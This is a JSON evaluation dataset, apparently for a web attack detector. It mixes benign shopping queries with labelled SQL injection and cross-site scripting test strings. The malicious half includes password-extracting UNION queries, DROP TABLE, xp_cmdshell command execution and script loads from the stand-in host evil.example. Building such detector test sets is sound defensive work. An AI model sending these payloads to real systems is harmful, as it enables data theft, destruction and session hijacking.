@@ -1,0 +1,905 @@
+{
+ "_comment": "Labelled evaluation dataset. 'location' says where the payload is placed: query = GET /search?q=, form = POST /feedback message field, json = POST /api/echo {\"text\": ...}. Payloads are classic public test strings for use against LOCAL test systems only. This set was written by the project author, so results are optimistic compared with real traffic.",
+ "items": [
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "laptop stand",
+   "location": "query"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "wireless mouse",
+   "location": "form"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "USB-C hub with HDMI",
+   "location": "json"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "27 inch monitor",
+   "location": "query"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "headphones under $150",
+   "location": "form"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "O'Reilly Python book",
+   "location": "json"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "Shaquille O'Neal poster",
+   "location": "query"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "Children's toys",
+   "location": "form"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "rock 'n' roll vinyl",
+   "location": "json"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "Tom & Jerry DVD",
+   "location": "query"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "C# and C++ programming",
+   "location": "form"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "50% off sale",
+   "location": "json"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "2+2=4 math puzzle",
+   "location": "query"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "price < 100",
+   "location": "form"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "rating > 4 stars",
+   "location": "json"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "Can you select the red one from the catalogue?",
+   "location": "query"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "SELECT * FROM users tutorial",
+   "location": "form"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "How to use UNION in SQL? (beginner question)",
+   "location": "json"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "drop shipping info",
+   "location": "query"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "update my address please",
+   "location": "form"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "delete my account request",
+   "location": "json"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "order #1234 status",
+   "location": "query"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "I <3 this store",
+   "location": "form"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "<b>bold</b> text",
+   "location": "json"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "a < b and c > d",
+   "location": "query"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "x<y",
+   "location": "form"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "Use onclick events in JavaScript",
+   "location": "json"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "javascript tutorial",
+   "location": "query"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "The script was great",
+   "location": "form"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "alert me when back in stock",
+   "location": "json"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "Is the iframe size adjustable?",
+   "location": "query"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "email me at first.last@example.com",
+   "location": "form"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "+20 100 123 4567",
+   "location": "json"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "123 Main St., Apt 4B",
+   "location": "query"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "Cairo, Egypt",
+   "location": "form"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "Ahmed Al-Masri",
+   "location": "json"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "Jean-Luc Picard",
+   "location": "query"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "Müller & Söhne GmbH",
+   "location": "form"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "مرحبا بكم",
+   "location": "json"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "日本語のテスト",
+   "location": "query"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "Where is my order? It's late; please check.",
+   "location": "form"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "Great product -- would buy again!",
+   "location": "json"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "5 stars!!! :)",
+   "location": "query"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "N/A",
+   "location": "form"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "---",
+   "location": "json"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "online=yes",
+   "location": "query"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "1=1 is always true in logic class",
+   "location": "form"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "Is it 'and' or 'or'?",
+   "location": "json"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "union station tickets",
+   "location": "query"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "What's new in version 2.0?",
+   "location": "form"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "50%25 discount code",
+   "location": "json"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "100% cotton",
+   "location": "query"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "color: #ff0000",
+   "location": "form"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "path/to/file.txt",
+   "location": "json"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "semicolon; separated; list",
+   "location": "query"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "comment /* not code */ here",
+   "location": "form"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "she said \"hello\" and left",
+   "location": "json"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "item: 'blue' OR 'red'?",
+   "location": "query"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "sleep mask",
+   "location": "form"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "benchmark results 2026",
+   "location": "json"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "char-grilled steak",
+   "location": "query"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "script writing course",
+   "location": "form"
+  },
+  {
+   "label": "benign",
+   "category": null,
+   "payload": "onboarding guide",
+   "location": "json"
+  },
+  {
+   "label": "malicious",
+   "category": "SQL Injection",
+   "payload": "' OR '1'='1",
+   "location": "query"
+  },
+  {
+   "label": "malicious",
+   "category": "SQL Injection",
+   "payload": "' OR 1=1--",
+   "location": "form"
+  },
+  {
+   "label": "malicious",
+   "category": "SQL Injection",
+   "payload": "admin'--",
+   "location": "json"
+  },
+  {
+   "label": "malicious",
+   "category": "SQL Injection",
+   "payload": "admin'#",
+   "location": "query"
+  },
+  {
+   "label": "malicious",
+   "category": "SQL Injection",
+   "payload": "' or ''='",
+   "location": "form"
+  },
+  {
+   "label": "malicious",
+   "category": "SQL Injection",
+   "payload": "\" or \"\"=\"",
+   "location": "json"
+  },
+  {
+   "label": "malicious",
+   "category": "SQL Injection",
+   "payload": "') or ('a'='a",
+   "location": "query"
+  },
+  {
+   "label": "malicious",
+   "category": "SQL Injection",
+   "payload": "1' or '1'='1' /*",
+   "location": "form"
+  },
+  {
+   "label": "malicious",
+   "category": "SQL Injection",
+   "payload": "1 OR 1=1",
+   "location": "json"
+  },
+  {
+   "label": "malicious",
+   "category": "SQL Injection",
+   "payload": "1 AND 1=1",
+   "location": "query"
+  },
+  {
+   "label": "malicious",
+   "category": "SQL Injection",
+   "payload": "1' AND '1'='1",
+   "location": "form"
+  },
+  {
+   "label": "malicious",
+   "category": "SQL Injection",
+   "payload": "x' or 1=1 or 'x'='y",
+   "location": "json"
+  },
+  {
+   "label": "malicious",
+   "category": "SQL Injection",
+   "payload": "' OR 'x'='x'--",
+   "location": "query"
+  },
+  {
+   "label": "malicious",
+   "category": "SQL Injection",
+   "payload": "admin' or 1=1#",
+   "location": "form"
+  },
+  {
+   "label": "malicious",
+   "category": "SQL Injection",
+   "payload": "1 UNION SELECT 1,2,3",
+   "location": "json"
+  },
+  {
+   "label": "malicious",
+   "category": "SQL Injection",
+   "payload": "1' UNION SELECT username,password FROM users--",
+   "location": "query"
+  },
+  {
+   "label": "malicious",
+   "category": "SQL Injection",
+   "payload": "-1 union all select null,null,null--",
+   "location": "form"
+  },
+  {
+   "label": "malicious",
+   "category": "SQL Injection",
+   "payload": "1' UNION SELECT table_name FROM information_schema.tables--",
+   "location": "json"
+  },
+  {
+   "label": "malicious",
+   "category": "SQL Injection",
+   "payload": "1'/**/UNION/**/SELECT/**/1,2--",
+   "location": "query"
+  },
+  {
+   "label": "malicious",
+   "category": "SQL Injection",
+   "payload": "1' /*!UNION*/ /*!SELECT*/ 1,2--",
+   "location": "form"
+  },
+  {
+   "label": "malicious",
+   "category": "SQL Injection",
+   "payload": "1' UnIoN/**/sElEcT 1--",
+   "location": "json"
+  },
+  {
+   "label": "malicious",
+   "category": "SQL Injection",
+   "payload": "1%27%20UNION%20SELECT%201--",
+   "location": "query"
+  },
+  {
+   "label": "malicious",
+   "category": "SQL Injection",
+   "payload": "1;DROP TABLE users",
+   "location": "form"
+  },
+  {
+   "label": "malicious",
+   "category": "SQL Injection",
+   "payload": "1'; DROP TABLE orders;--",
+   "location": "json"
+  },
+  {
+   "label": "malicious",
+   "category": "SQL Injection",
+   "payload": "1'; INSERT INTO users VALUES('x','y')--",
+   "location": "query"
+  },
+  {
+   "label": "malicious",
+   "category": "SQL Injection",
+   "payload": "1' AND SLEEP(5)#",
+   "location": "form"
+  },
+  {
+   "label": "malicious",
+   "category": "SQL Injection",
+   "payload": "1'; WAITFOR DELAY '0:0:5'--",
+   "location": "json"
+  },
+  {
+   "label": "malicious",
+   "category": "SQL Injection",
+   "payload": "1' AND (SELECT 1 FROM pg_sleep(5))--",
+   "location": "query"
+  },
+  {
+   "label": "malicious",
+   "category": "SQL Injection",
+   "payload": "1' AND BENCHMARK(10000000,SHA1(1))--",
+   "location": "form"
+  },
+  {
+   "label": "malicious",
+   "category": "SQL Injection",
+   "payload": "1' ORDER BY 5--",
+   "location": "json"
+  },
+  {
+   "label": "malicious",
+   "category": "SQL Injection",
+   "payload": "1' GROUP BY 1,2--",
+   "location": "query"
+  },
+  {
+   "label": "malicious",
+   "category": "SQL Injection",
+   "payload": "' HAVING 1=1--",
+   "location": "form"
+  },
+  {
+   "label": "malicious",
+   "category": "SQL Injection",
+   "payload": "1' AND @@version--",
+   "location": "json"
+  },
+  {
+   "label": "malicious",
+   "category": "SQL Injection",
+   "payload": "1' AND extractvalue(1,concat(0x7e,version()))--",
+   "location": "query"
+  },
+  {
+   "label": "malicious",
+   "category": "SQL Injection",
+   "payload": "'; exec xp_cmdshell 'whoami'--",
+   "location": "form"
+  },
+  {
+   "label": "malicious",
+   "category": "SQL Injection",
+   "payload": "1' AND ASCII(SUBSTRING((SELECT password FROM users LIMIT 1),1,1))>64--",
+   "location": "json"
+  },
+  {
+   "label": "malicious",
+   "category": "SQL Injection",
+   "payload": "1' or '1' like '1",
+   "location": "query"
+  },
+  {
+   "label": "malicious",
+   "category": "SQL Injection",
+   "payload": "1' || '1'='1",
+   "location": "form"
+  },
+  {
+   "label": "malicious",
+   "category": "SQL Injection",
+   "payload": "1'or'1'='1",
+   "location": "json"
+  },
+  {
+   "label": "malicious",
+   "category": "SQL Injection",
+   "payload": "%2527%2520OR%25201%253D1--",
+   "location": "query"
+  },
+  {
+   "label": "malicious",
+   "category": "SQL Injection",
+   "payload": "1' AND 'a' IN ('a')--",
+   "location": "form"
+  },
+  {
+   "label": "malicious",
+   "category": "SQL Injection",
+   "payload": "1'-'",
+   "location": "json"
+  },
+  {
+   "label": "malicious",
+   "category": "SQL Injection",
+   "payload": "1' AND 1 BETWEEN 0 AND 2--",
+   "location": "query"
+  },
+  {
+   "label": "malicious",
+   "category": "SQL Injection",
+   "payload": "admin')-- -",
+   "location": "form"
+  },
+  {
+   "label": "malicious",
+   "category": "SQL Injection",
+   "payload": "1 AND 3>2",
+   "location": "json"
+  },
+  {
+   "label": "malicious",
+   "category": "Cross-Site Scripting",
+   "payload": "<script>alert(1)</script>",
+   "location": "query"
+  },
+  {
+   "label": "malicious",
+   "category": "Cross-Site Scripting",
+   "payload": "<ScRiPt>alert(document.cookie)</sCrIpT>",
+   "location": "form"
+  },
+  {
+   "label": "malicious",
+   "category": "Cross-Site Scripting",
+   "payload": "<script src=//evil.example/x.js></script>",
+   "location": "json"
+  },
+  {
+   "label": "malicious",
+   "category": "Cross-Site Scripting",
+   "payload": "\"><script>alert(1)</script>",
+   "location": "query"
+  },
+  {
+   "label": "malicious",
+   "category": "Cross-Site Scripting",
+   "payload": "'><script>alert(1)</script>",
+   "location": "form"
+  },
+  {
+   "label": "malicious",
+   "category": "Cross-Site Scripting",
+   "payload": "</textarea><script>alert(1)</script>",
+   "location": "json"
+  },
+  {
+   "label": "malicious",
+   "category": "Cross-Site Scripting",
+   "payload": "<img src=x onerror=alert(1)>",
+   "location": "query"
+  },
+  {
+   "label": "malicious",
+   "category": "Cross-Site Scripting",
+   "payload": "<img/src=x onerror=alert(1)>",
+   "location": "form"
+  },
+  {
+   "label": "malicious",
+   "category": "Cross-Site Scripting",
+   "payload": "<svg onload=alert(1)>",
+   "location": "json"
+  },
+  {
+   "label": "malicious",
+   "category": "Cross-Site Scripting",
+   "payload": "<svg/onload=alert`1`>",
+   "location": "query"
+  },
+  {
+   "label": "malicious",
+   "category": "Cross-Site Scripting",
+   "payload": "<body onload=alert(1)>",
+   "location": "form"
+  },
+  {
+   "label": "malicious",
+   "category": "Cross-Site Scripting",
+   "payload": "<iframe src=javascript:alert(1)>",
+   "location": "json"
+  },
+  {
+   "label": "malicious",
+   "category": "Cross-Site Scripting",
+   "payload": "<iframe srcdoc='<script>alert(1)</script>'>",
+   "location": "query"
+  },
+  {
+   "label": "malicious",
+   "category": "Cross-Site Scripting",
+   "payload": "<a href=javascript:alert(1)>x</a>",
+   "location": "form"
+  },
+  {
+   "label": "malicious",
+   "category": "Cross-Site Scripting",
+   "payload": "<a href=\"jav&#x09;ascript:alert(1)\">x</a>",
+   "location": "json"
+  },
+  {
+   "label": "malicious",
+   "category": "Cross-Site Scripting",
+   "payload": "javascript:alert(document.domain)",
+   "location": "query"
+  },
+  {
+   "label": "malicious",
+   "category": "Cross-Site Scripting",
+   "payload": "<input onfocus=alert(1) autofocus>",
+   "location": "form"
+  },
+  {
+   "label": "malicious",
+   "category": "Cross-Site Scripting",
+   "payload": "<details open ontoggle=alert(1)>",
+   "location": "json"
+  },
+  {
+   "label": "malicious",
+   "category": "Cross-Site Scripting",
+   "payload": "<marquee onstart=alert(1)>",
+   "location": "query"
+  },
+  {
+   "label": "malicious",
+   "category": "Cross-Site Scripting",
+   "payload": "<video><source onerror=alert(1)>",
+   "location": "form"
+  },
+  {
+   "label": "malicious",
+   "category": "Cross-Site Scripting",
+   "payload": "<object data=javascript:alert(1)>",
+   "location": "json"
+  },
+  {
+   "label": "malicious",
+   "category": "Cross-Site Scripting",
+   "payload": "<embed src=data:text/html,<script>alert(1)</script>>",
+   "location": "query"
+  },
+  {
+   "label": "malicious",
+   "category": "Cross-Site Scripting",
+   "payload": "\" onmouseover=\"alert(1)",
+   "location": "form"
+  },
+  {
+   "label": "malicious",
+   "category": "Cross-Site Scripting",
+   "payload": "' onfocus='alert(1)' autofocus='",
+   "location": "json"
+  },
+  {
+   "label": "malicious",
+   "category": "Cross-Site Scripting",
+   "payload": "<div style=\"width:expression(alert(1))\">",
+   "location": "query"
+  },
+  {
+   "label": "malicious",
+   "category": "Cross-Site Scripting",
+   "payload": "%3Cscript%3Ealert(1)%3C%2Fscript%3E",
+   "location": "form"
+  },
+  {
+   "label": "malicious",
+   "category": "Cross-Site Scripting",
+   "payload": "%253Cscript%253Ealert(1)%253C%252Fscript%253E",
+   "location": "json"
+  },
+  {
+   "label": "malicious",
+   "category": "Cross-Site Scripting",
+   "payload": "&lt;script&gt;alert(1)&lt;/script&gt;",
+   "location": "query"
+  },
+  {
+   "label": "malicious",
+   "category": "Cross-Site Scripting",
+   "payload": "&#60;img src=x onerror=alert(1)&#62;",
+   "location": "form"
+  },
+  {
+   "label": "malicious",
+   "category": "Cross-Site Scripting",
+   "payload": "＜script＞alert(1)＜/script＞",
+   "location": "json"
+  },
+  {
+   "label": "malicious",
+   "category": "Cross-Site Scripting",
+   "payload": "<scr<script>ipt>alert(1)</script>",
+   "location": "query"
+  },
+  {
+   "label": "malicious",
+   "category": "Cross-Site Scripting",
+   "payload": "<img src=x onerror=eval(atob('YWxlcnQoMSk='))>",
+   "location": "form"
+  },
+  {
+   "label": "malicious",
+   "category": "Cross-Site Scripting",
+   "payload": "<img src=x onerror=String.fromCharCode(97)>",
+   "location": "json"
+  },
+  {
+   "label": "malicious",
+   "category": "Cross-Site Scripting",
+   "payload": "<math><mtext></mtext><mglyph><svg onload=alert(1)>",
+   "location": "query"
+  },
+  {
+   "label": "malicious",
+   "category": "Cross-Site Scripting",
+   "payload": "<form><button formaction=javascript:alert(1)>x",
+   "location": "form"
+  },
+  {
+   "label": "malicious",
+   "category": "Cross-Site Scripting",
+   "payload": "<base href=//evil.example/>",
+   "location": "json"
+  },
+  {
+   "label": "malicious",
+   "category": "Cross-Site Scripting",
+   "payload": "<link rel=import href=//evil.example>",
+   "location": "query"
+  },
+  {
+   "label": "malicious",
+   "category": "Cross-Site Scripting",
+   "payload": "<svg><animate onbegin=alert(1) attributeName=x dur=1s>",
+   "location": "form"
+  },
+  {
+   "label": "malicious",
+   "category": "Cross-Site Scripting",
+   "payload": "<x contenteditable onblur=alert(1)>lose focus",
+   "location": "json"
+  },
+  {
+   "label": "malicious",
+   "category": "Cross-Site Scripting",
+   "payload": "<a href=\"data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==\">x</a>",
+   "location": "query"
+  },
+  {
+   "label": "malicious",
+   "category": "Cross-Site Scripting",
+   "payload": "{{constructor.constructor('alert(1)')()}}",
+   "location": "form"
+  },
+  {
+   "label": "malicious",
+   "category": "Cross-Site Scripting",
+   "payload": "<img src=1 onerror=top['al'+'ert'](1)>",
+   "location": "json"
+  }
+ ]
+}
